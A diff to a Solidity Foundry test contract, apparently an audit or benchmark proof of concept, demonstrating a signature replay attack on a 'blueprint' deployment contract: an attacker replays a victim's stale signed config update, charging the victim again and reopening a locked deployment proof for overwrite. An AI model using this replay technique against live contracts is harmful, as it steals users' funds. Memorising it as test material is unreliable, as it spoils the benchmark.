@@ -3,80 +3,85 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_112_L12_r1 is ExhibitHarness {
-    function exploit() internal override {
-        address alice = vm.addr(0xA11CE);
-        address bob = address(0xB0B);
-        address worker = workerAddress;
+    address alice;
+    address bob;
+    bytes32 reqId;
+    uint256 constant UPDATE_COST = 1e17;
 
+    function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
 
-        _setupPayment();
+        alice = vm.addr(0xA11CE);
+        bob = vm.addr(0xB0B);
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
 
-        bytes32 requestID = _createAgent(alice, worker);
+        _setupProtocol();
+        reqId = _aliceCreatesAgent();
 
-        _setWorkerKey(worker, hex"01");
+        // worker picks up the deployment request
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, reqId);
 
-        string memory cfg = "config1";
-        string memory url = "app.crestal.network";
-        (bytes memory sig, address signer) = generateSignature(projectId, cfg, url);
-        assertEq(signer, alice, "signer mismatch");
-
-        _update(alice, requestID, cfg, sig);
-
-        _setWorkerKey(worker, hex"02");
-        assertEq(
-            keccak256(blueprint.getWorkerPublicKey(worker)),
-            keccak256(hex"02"),
-            "worker key not rotated"
-        );
-
-        _submitProof(worker, requestID, "proof1");
-        assertEq(uint256(_status(requestID)), 5, "not GeneratedProof");
-
-        _update(bob, requestID, cfg, sig);
-        assertEq(uint256(_status(requestID)), 2, "status not reset to Pickup");
-
-        _submitProof(worker, requestID, "proof2");
-        assertEq(blueprint.getDeploymentProof(requestID), "proof2", "proof not overwritten");
-    }
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
-    }
-
-    function _createAgent(address alice, address worker) private returns (bytes32) {
+        // Alice's two legitimate signed config updates (digest has no nonce / requestID)
+        (bytes memory sig1,) = generateSignature(projectId, "config-v1", "app.crestal.network");
         vm.prank(alice);
-        return blueprint.createAgentWithToken(
-            projectId, "proposal", worker, "server", address(mockToken)
+        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), projectId, reqId, "config-v1", sig1);
+        (bytes memory sig2,) = generateSignature(projectId, "config-v2", "app.crestal.network");
+        vm.prank(alice);
+        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), projectId, reqId, "config-v2", sig2);
+
+        // worker submits final proof -> status GeneratedProof, proof locked
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projectId, reqId, "proof-final");
+        assertEq(blueprint.getDeploymentProof(reqId), "proof-final");
+        assertFalse(_trySubmitProof("proof-evil"), "proof should be locked before replay");
+
+        // === ATTACK: Bob replays Alice's stale signature for config-v1 ===
+        uint256 balBefore = mockToken.balanceOf(alice);
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.updateWorkerDeploymentConfigWithSig.selector,
+            address(mockToken),
+            projectId,
+            reqId,
+            "config-v1",
+            sig1
         );
+        bool ok = _bypass("replayStaleConfigSignature", address(blueprint), data);
+        assertTrue(ok, "signature replay failed");
+
+        // Alice was charged again for a stale update she never requested
+        assertEq(mockToken.balanceOf(alice), balBefore - UPDATE_COST, "victim not charged by replay");
+
+        // status was reset from GeneratedProof back to Pickup: worker can overwrite the proof
+        assertTrue(_trySubmitProof("proof-old"), "worker cannot resubmit proof after replay");
+        assertEq(blueprint.getDeploymentProof(reqId), "proof-old", "deployment proof not overwritten by replay");
     }
 
-    function _setWorkerKey(address worker, bytes memory key) private {
-        vm.prank(worker);
-        blueprint.setWorkerPublicKey(key);
+    function _setupProtocol() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), UPDATE_COST);
     }
 
-    function _update(address caller, bytes32 requestID, string memory cfg, bytes memory sig) private {
-        vm.prank(caller);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, requestID, cfg, sig
+    function _aliceCreatesAgent() private returns (bytes32 rid) {
+        mockToken.mint(alice, 10e18);
+        vm.startPrank(alice);
+        mockToken.approve(address(blueprint), 10e18);
+        rid = blueprint.createAgentWithToken(
+            projectId, "b64proposal", address(0), "https://crestal.network", address(mockToken)
         );
+        vm.stopPrank();
     }
 
-    function _submitProof(address worker, bytes32 requestID, string memory proof) private {
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(projectId, requestID, proof);
-    }
-
-    function _status(bytes32 requestID) private view returns (uint8 s) {
-        (bool ok, bytes memory data) = address(blueprint).staticcall(
-            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", requestID)
-        );
-        require(ok, "status call failed");
-        address deployWorker;
-        (s, deployWorker) = abi.decode(data, (uint8, address));
+    function _trySubmitProof(string memory proof) private returns (bool ok) {
+        vm.prank(workerAddress);
+        try blueprint.submitProofOfDeployment(projectId, reqId, proof) {
+            ok = true;
+        } catch {
+            ok = false;
+        }
     }
 }
